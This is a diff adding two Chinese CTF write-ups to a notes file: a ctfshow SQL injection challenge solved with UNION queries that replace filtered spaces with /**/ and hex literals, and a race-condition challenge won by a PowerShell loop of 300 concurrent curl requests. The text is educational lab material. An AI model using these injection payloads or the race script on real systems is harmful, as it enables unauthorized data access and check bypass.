@@ -88,6 +88,8 @@ image: ./images/cover3.jpg
   - [七.2025新春挑战赛-入侵分析（Web-插件漏洞 CVE-2020-25213）](#七2025新春挑战赛-入侵分析web-插件漏洞-cve-2020-25213)
   - [八.极客大挑战 2023 web-n00b_Upload（Web-文件上传 RCE）](#八极客大挑战-2023-web-n00b_uploadweb-文件上传-rce)
   - [九.ctfshow web4（Web-文件包含 LFI）](#九ctfshow-web4web-文件包含-lfi)
+  - [十.ctfshow web7（Web-SQL注入 UNION 联合注入）](#十ctfshow-web7web-sql注入-union-联合注入)
+  - [十一.ctfshow 红包题第六弹（Web-条件竞争 TOCTOU）](#十一ctfshow-红包题第六弹web-条件竞争-toctou)
 
 ---
 #  一.CTFshow SQL 
@@ -4939,3 +4941,343 @@ ctfshow{b8811611-4249-46d0-b7c0-d1c5fe49b36b}
 - **干扰项**：出题人故意放的假 flag，用来消耗你的时间。
 
 **一句话总结**：<font color="red">`include` 没有过滤，就先当读取器用；读 `/etc/passwd` 证明能读，读 `nginx.conf` 找到 webroot，再去 webroot 上一级的 `/var/www/flag.txt` 拿真 flag —— 别在 `/flag` 和 `/tmp/flag.txt` 上耗时间。</font>
+
+---
+
+
+## 十.ctfshow web7（Web-SQL注入 UNION 联合注入）
+
+### 1.题目与思路
+
+| 项 | 内容 |
+|---|---|
+| 题目 | ctf.show · web7 |
+| 类型 | Web / SQL 注入（数字型注入 + UNION 联合查询，空格被过滤） |
+| 入口 | `GET /index.php?id=` |
+| 结果 | 3 列回显，读出库 `web7` 的 `flag` 表 |
+| Flag | `ctfshow{a29a8ae9-7a6a-490b-9e66-4697a405ae75}`（本次环境，重开环境 flag 会变，以当次实例为准） |
+
+**一句话思路**：`?id=1` 是文章详情页，`?id=1 and 1=1` 却回一句 `sql inject error` —— 这不是 MySQL 的语法报错，是源码里自己 `die()` 出来的；所以先别急着上 payload，先把"它到底在拦哪个字符"试清楚（结论：只拦空格），再用 `/**/` 当空格把整条 `union select` 重新拼回去。
+
+---
+
+### 2.先确认注入点，再看它在拦什么
+
+```http
+GET /index.php?id=1 HTTP/1.1
+Host: 451e0c12-345d-48ab-8a1a-ad45d7544b17.challenge.ctf.show
+```
+
+返回 2133 字节，是《If》那篇文章：
+
+![alt text](./images/weekly/image-107.png)
+
+接着换几个 payload，看**响应长度**就够了 —— 正常文章页都是 2133 字节左右，被拦就是 345 字节的 `sql inject error`：
+
+| payload | 长度 | 现象 |
+|---|---|---|
+| `?id=1` | 2133 | 正常文章 |
+| `?id=1 and 1=1` | 345 | `sql inject error` |
+| `?id=1/**/and/**/1=1` | 2133 | 正常文章 |
+| `?id=1%09and%091=1` | 2133 | 正常文章 |
+| `?id=1 union select 1,2,3` | 345 | `sql inject error` |
+
+![alt text](./images/weekly/image-108.png)
+
+对比第 2、3 行就能看出结论：<font color="red">`and` 这个词本身没被拦，被拦的是它两边的空格（0x20）；换成内联注释 `/**/` 或 URL 编码的 Tab `%09` 就活了。</font>换成注释后，页面又是完整那篇文章：
+
+![alt text](./images/weekly/image-109.png)
+
+再补一个细节：`?id=1'`（末尾带一个单引号）照样正常回显文章，说明闭合符号在这里**无关紧要** —— 源码大概是 `select * from page where id=$id`，数字型注入，没有用引号把变量包起来。这就是为什么后面的 payload 全都不需要 `'` 去闭合。
+
+---
+
+### 3.找"空格的替身"
+
+三个候选实测：
+
+```text
+/**/   → 可用（MySQL 把内联注释当空白处理）
+%09    → 可用（Tab 也是空白字符）
++      → 不可用（URL 里 + 会被解码成空格，等于自己撞墙）
+```
+
+顺带一条教训：`?id=1+and+1=1` 报的是 `sql inject error`，很多人会以为 `and` 被过滤了，其实是 `+` 解码出来的空格把它送进了 WAF。<font color="red">看报错先看"它拦的是哪个字符"，别先怀疑关键字。</font>
+
+---
+
+### 4.定列数、找回显位
+
+```text
+?id=-1/**/union/**/select/**/1,2,3
+?id=-1/**/union/**/select/**/1,2,3,4
+```
+
+第一条页面里出现 `<h4>2</h4>` 和正文 `3`，说明**一共 3 列**，而且回显位很明确：
+
+![alt text](./images/weekly/image-110.png)
+
+| 列 | 出现在页面哪里 |
+|---|---|
+| 第 1 列 | 不显示（被 HTML 结构吃掉） |
+| 第 2 列 | 标题的 `<h4>...</h4>` |
+| 第 3 列 | 文章正文位置 |
+
+第二条 4 列时整页没有文章输出（`union` 列数不匹配，MySQL 报错被吞掉），只剩 403 字节的骨架页。所以后面所有数据都往**第 2 列**塞。
+
+关于 `-1`：原查询用 `id=1` 会先查出《If》，union 的结果只能追加在后面；改成 `-1`（一个查不到任何行的 id）让前半段空掉，页面上就只剩 union 自己的输出，干净。
+
+---
+
+### 5.爆库、爆表
+
+```text
+?id=-1/**/union/**/select/**/1,database(),3        → web7
+?id=-1/**/union/**/select/**/1,version(),3         → 10.3.18-MariaDB
+?id=-1/**/union/**/select/**/1,user(),3            → root@localhost
+?id=-1/**/union/**/select/**/1,group_concat(table_name),3/**/from/**/information_schema.tables/**/where/**/table_schema=database()
+                                                    → flag,page,user
+```
+
+![alt text](./images/weekly/image-111.png)
+
+`user()` 是 `root@localhost` —— 数据库账号直接是 root，权限全开，`information_schema` 随便查。<font color="red">这也是这题为什么能一路 UNION 读到底：不需要堆叠、不需要文件读写，纯 select 就够。</font>
+
+---
+
+### 6.读 flag：先猜列名，再用十六进制正经查
+
+先猜一次：
+
+```text
+?id=-1/**/union/**/select/**/1,group_concat(flag),3/**/from/**/flag
+```
+
+直接回显：
+
+```text
+ctfshow{a29a8ae9-7a6a-490b-9e66-4697a405ae75}
+```
+
+![alt text](./images/weekly/image-112.png)
+
+表名就叫 `flag`，列名也叫 `flag`，所以这一步没花第二条请求。补一句：ctf.show 每重新开一次环境，库里的 flag 会重新生成（我前后两个实例拿到的值就不一样），<font color="red">写 WP 记的是当次实例的值，提交也以当前环境页面回显为准。</font>
+
+出于"流程要完整"的强迫症，补一条正规查列名的：
+
+```text
+?id=-1/**/union/**/select/**/1,group_concat(column_name),3/**/from/**/information_schema.columns/**/where/**/table_name=0x666c6167
+```
+
+回显 `flag`。
+
+这里特意把 `'flag'` 写成 `0x666c6167`，是 `0x66 6c 61 67` 逐字节转十六进制的结果 —— <font color="red">当引号、空格都可能被 WAF 盯上的时候，字符串字面量用十六进制写法最稳，不用管转义，也不占空格。</font>
+
+---
+
+### 7.复盘要点
+
+| 步骤 | 目的 | payload | 响应长度 |
+|---|---|---|---|
+| 1 | 确认注入点 | `?id=1` | 2133 |
+| 2 | 确认拦的是空格不是关键字 | `1 and 1=1` / `1/**/and/**/1=1` | 345 / 2133 |
+| 3 | 找空格替身 | `/**/`、`%09` | — |
+| 4 | 定列数 + 回显位 | `-1/**/union/**/select/**/1,2,3` | 439 |
+| 5 | 爆库表 | `database()`、`information_schema.tables` | 442 / 452 |
+| 6 | 取 flag | `group_concat(flag) from flag` | 483 |
+
+---
+
+### 8.踩坑记录
+
+- **`1+and+1=1` 报错不等于 `and` 被禁**：`+` 解码成空格，是空格踩了规则。
+- **`sql inject error` 是自定义拦截，不是数据库报错**：MySQL 的报错会带 `You have an error in your SQL syntax`，这里只有一句人话，说明是 PHP 里 `if(过滤到了) die()`。
+- **`1/**/union/**/select/**/1,2,3` 有回显，`1 union select 1,2,3` 直接报错**：同一段逻辑，差的就是空格。
+- **flag 会随环境变**：同一个 challenge 重开容器，`flag` 表里的值会重新生成，别拿旧截图里的值去提交。
+- **别一上来就 sqlmap**：这题只有"空格"一道坎，手工五条请求就出 flag，跑工具反而要处理它的 `--tamper` 和误报。
+
+---
+
+### 9.名词解释
+
+- **数字型注入**：SQL 里变量没被引号包裹（`where id=$id`），所以不用闭合引号，直接拼 `and`、`union`。
+- **UNION 联合查询**：把第二条 `select` 的结果接到第一条后面一起返回；要求两边列数一致，所以先定列数。
+- **回显位**：union 的结果里，哪一列会被页面的哪个位置打印出来；找到它才能把数据"读出来"。
+- **information_schema**：MySQL/MariaDB 自带的元数据库，存着所有库、表、列的名字，`tables`、`columns` 两张表最常用。
+- **group_concat()**：把一列的多行值拼成一个字符串，一次请求就能把整列拉完，比逐行 `limit` 快得多。
+- **内联注释 `/**/`**：MySQL 里 `/* */` 之间的内容会被当注释忽略，但它同时充当了"空白分隔符"，所以常被用来代替被过滤的空格（`union/**/select`）。
+- **WAF**：Web 应用防火墙，这里是一个很朴素的字符黑名单，只拦了空格。
+- **`0x666c6167`**：字符串 `flag` 的十六进制写法，MySQL 会把它当字符串字面量用，用来绕引号过滤。
+
+**一句话总结**：<font color="red">这题只设了一道门 —— 空格。先用"长度 2133 / 345"把"拦的是空格而不是 and"试出来，再用 `/**/` 和 `%09` 当空格、`-1` 清场、第 2 列接回显，`information_schema` 报出 `flag,page,user` 三张表，最后 `group_concat(flag) from flag` 一把梭；数字型注入连引号都不用闭合，全程五条请求，不需要任何脚本。</font>
+
+---
+
+
+## 十一.ctfshow 红包题第六弹（Web-条件竞争 TOCTOU）
+
+### 1.题目与思路
+
+| 项 | 内容 |
+|---|---|
+| 题目 | ctf.show · 红包题第六弹 |
+| 类型 | Web / 条件竞争（TOCTOU）+ 哈希校验绕过 |
+| 入口 | `GET /`、`GET /login.php?u=&p=`、`POST /check.php?token=` |
+| 结果 | 抢在 `md5_file()` 与 `hash_file()` 之间改写 `flag.dat`，服务端回 flag |
+| Flag | `ctfshow{c54ba66d-ddf9-45b9-b80d-72a268af9213}`（本次环境，重开环境会变） |
+
+**一句话思路**：页面看着是个登录框，实际登录那段只是个幌子 —— 真正干活的是 `check.php`：它先把 token 跟 `md5(date('i'))` 对一下，再把 POST 体整段覆盖写进 `flag.dat`，然后要求 `flag.dat` 与 `key.dat` 的 **MD5 相同、SHA512 不同**。这两个条件正常不可能同时成立，唯一的路是让另一条请求在"算完 MD5、还没算 SHA512"的那个缝隙里把文件换掉 —— 也就是条件竞争。
+
+---
+
+### 2.页面只是壳，先看它把请求发去哪
+
+![alt text](./images/weekly/image-113.png)
+
+页面上就是用户名、密码、登录按钮，但真正的逻辑全在这段前端 JS 里：
+
+```javascript
+xhr.open('GET', "login.php?u="+u+"&p="+p);        // 第一步：登录，返回一份二进制
+xhr.responseType = 'arraybuffer';
+...
+oReq.open("POST", "check.php?token="+token+"&php://input", true);  // 第二步：把二进制丢给 check.php
+oReq.send(data);
+```
+
+两个关键点：
+
+- `token` 不是随机数，是**直接写死在 HTML 里的常量** `b4b147bc522828731f1a016bfa72c073`，说明它跟用户名密码无关；
+- 后面那个 `&php://input` 是个障眼参数，真正读请求体的还是 `check.php` 里的 `file_get_contents('php://input')`。
+
+顺手试了下 `login.php`：`?u=1&p=1` 恒定回 27 字节的 `username or password error!`，`' or 1=1#`、`union select` 也全是同一句话，**没有任何 SQL 报错或长度差异** —— 它不是注入点，就是个摆设。所以这题的正道在 `check.php`，直接跳过登录。
+
+---
+
+### 3.把 token 的规则对上：md5(当前分钟)
+
+页面里那个 32 位十六进制，第一反应是 MD5。抓页面时服务器时间刚好是整分（`Date` 头 `11:00:55`），试一下"分钟数"：
+
+```text
+md5("00") = b4b147bc522828731f1a016bfa72c073   ← 和页面里的 token 一致
+md5("04") = 7d0665438e81d8eceb98c1e31fca80c1
+```
+
+<font color="red">token = `md5(date('i'))`，`date('i')` 是两位的分钟（带前导零），所以它**每分钟变一次**。</font>这意味不能拿页面里那个旧 token 去发包，必须在**发请求的同一分钟**现算一次，跨分钟就必然 `token error`。
+
+---
+
+### 4.key.dat 就摆在网站根目录
+
+原题是 `web.zip` 源码泄露里带出 `check.php.bak`，这个实例更直接 —— 目录里就有 `key.dat`：
+
+```http
+GET /key.dat HTTP/1.1
+Host: ef810bd6-897c-4bc6-8ac6-446342623870.challenge.ctf.show
+```
+
+返回 192 字节（内容是 `Hello World!` 开头的一小段二进制），MD5：
+
+```text
+dc107076e77b31c6142b584defd2b125
+```
+
+<font color="red">拿到 key.dat 就等于拿到了"MD5 那一关"的答案，剩下的只剩 SHA512 这一关怎么绕。</font>用 `curl -o` 直接落盘，别用 `Get-Content` 读，那样会把二进制当文本处理、换行被改写，MD5 立刻就不对了。
+
+---
+
+### 5.反推 check.php 的判断流程
+
+按行为推出来的逻辑大概是这样：
+
+```php
+$token = md5(date('i'));
+if ($_GET['token'] !== $token) { echo '{"error":"1","errormsg":"token error"}'; exit; }
+
+$data = file_get_contents('php://input');
+file_put_contents('flag.dat', $data);          // 覆盖写，不是追加
+
+if (md5_file('flag.dat') === md5_file('key.dat')) {
+    if (hash_file('sha512', 'flag.dat') !== hash_file('sha512', 'key.dat')) {
+        // success = 1，把 flag 拼进 msg
+    } else {
+        // errormsg = "same file"
+    }
+} else {
+    // errormsg = "md5 error"
+}
+```
+
+验证也很干脆：
+
+```bash
+# 只传 key.dat 本身
+curl -sk -X POST --data-binary @key.dat "…/check.php?token=<md5(当前分钟)>"
+# => {"success":"0","msg":"","error":"1","errormsg":"same file"}
+
+# 传随便一份内容
+curl -sk -X POST --data-binary @junk.bin "…/check.php?token=<md5(当前分钟)>"
+# => {"success":"0","msg":"","error":"1","errormsg":"md5 error"}
+```
+
+两个回显正好对应两个分支：**传 key.dat → MD5 过、SHA512 也过 → `same file`；传别的 → MD5 就挂 → `md5 error`**。也就是说"MD5 相同且 SHA512 不同"这条件，靠一份文件永远满足不了。
+
+---
+
+### 6.打时间差：让文件在两次哈希之间被换掉
+
+`md5_file()` 和 `hash_file()` 是两次独立读盘，中间没有任何锁。<font color="red">只要在 A 请求算完 MD5、还没开始算 SHA512 的这几微秒里，B 请求把 `flag.dat` 覆写成别的内容，A 就会看到"MD5 对得上、SHA512 对不上"，直接把 flag 吐出来。</font>
+
+这不能靠手点，得并发。我用 PowerShell 直接拉起 300 个 `curl` 进程，一半发 `key.dat`、一半发 300 字节杂物，交错着打：
+
+```powershell
+$t = Md5Str((Get-Date).ToString('mm'))     # 现算当前分钟的 token
+for($i=0;$i -lt 300;$i++){
+  $f = if($i % 2 -eq 0){'key.dat'}else{'junk.bin'}
+  Start-Process curl.exe -ArgumentList @('-sk','-X','POST','--data-binary',"@$f","$url/check.php?token=$t") `
+    -RedirectStandardOutput "o$i.txt" -NoNewWindow
+}
+```
+
+每份输出单独落文件，跑完统一扫 `success":"1"`。这次**第 48 个请求命中**：
+
+```json
+{"success":"1","msg":"\u4eba\u8138\u8bc6\u522b\u6210\u529f!ctfshow{c54ba66d-ddf9-45b9-b80d-72a268af9213}","error":"0","errormsg":""}
+```
+
+`\u4eba\u8138\u8bc6\u522b\u6210\u529f` 就是"人脸识别成功"，后面直接拼着 flag。
+
+---
+
+### 7.复盘要点
+
+| 步骤 | 目的 | 动作 |
+|---|---|---|
+| 1 | 找真正的入口 | 读前端 JS，确认逻辑都在 `check.php` |
+| 2 | 排除 login | `login.php` 各种 payload 回显恒定 27 字节，不是注入点 |
+| 3 | 对出 token 规则 | `md5("00")` 与页面 token 一致 → `md5(date('i'))` |
+| 4 | 拿 MD5 答案 | `GET /key.dat`，192 字节，`curl -o` 落盘 |
+| 5 | 验证两个分支 | `key.dat` → `same file`；杂物 → `md5 error` |
+| 6 | 打竞争 | 300 并发，一半 key 一半杂物，命中第 48 个 |
+
+---
+
+### 8.踩坑记录
+
+- **token 不能抄页面里的**：它是渲染那一刻的分钟，隔一分钟就废，必须请求时现算，且 `date('i')` 带前导零（`"04"` 不是 `"4"`）。
+- **key.dat 必须用 `curl -o` 原样下载**：`Get-Content` 会按行拆分再拼回，二进制里的 `0x0A`、`0x0D` 被改写，MD5 直接变。
+- **`flag.dat` 是覆盖写**：所以并发里两种内容要交错发，先全发 key 再全发杂物是打不出缝隙的。
+- **等待回显别看"请求成功"**：`same file`、`md5 error` 都是 HTTP 200，只有 `success":"1"` 才算赢。
+- **别写 python 脚本**：这题只需要"同一分钟、同一时刻、两种内容"，PowerShell 起 `curl` 进程就够，脚本反而要处理会话和线程池。
+
+---
+
+### 9.名词解释
+
+- **TOCTOU（Time-of-Check to Time-of-Use）**：检查和使用之间存在时间差，检查时文件是 A，使用时已经被换成 B。
+- **条件竞争**：多个请求同时操作同一份资源，谁先谁后不确定，靠"抢时序"拿到非预期结果。
+- **`md5_file()` / `hash_file()`**：PHP 里对**文件内容**算哈希的函数，各读一次盘，互不加锁。
+- **`date('i')`**：PHP 取"分钟"，两位、带前导零，所以 `md5(date('i'))` 每分钟换一个值。
+- **覆盖写 vs 追加写**：`file_put_contents($f,$d)` 覆盖；带 `FILE_APPEND` 才是追加，这题是覆盖，才能被"换掉"。
+- **`arraybuffer`**：前端把响应当二进制收，说明 `login.php` 原本要回一份文件流（这里用不上）。
+
+**一句话总结**：<font color="red">登录框是幌子，真入口是 `check.php`；token 就是 `md5(当前分钟)`，`key.dat` 直接可下，于是"MD5 相同"这关白送；真正要绕的是"SHA512 必须不同"—— 只能在 `md5_file()` 和 `hash_file()` 之间把 `flag.dat` 换掉，300 个并发 curl 交错打，第 48 个请求抢进了那道缝。</font>
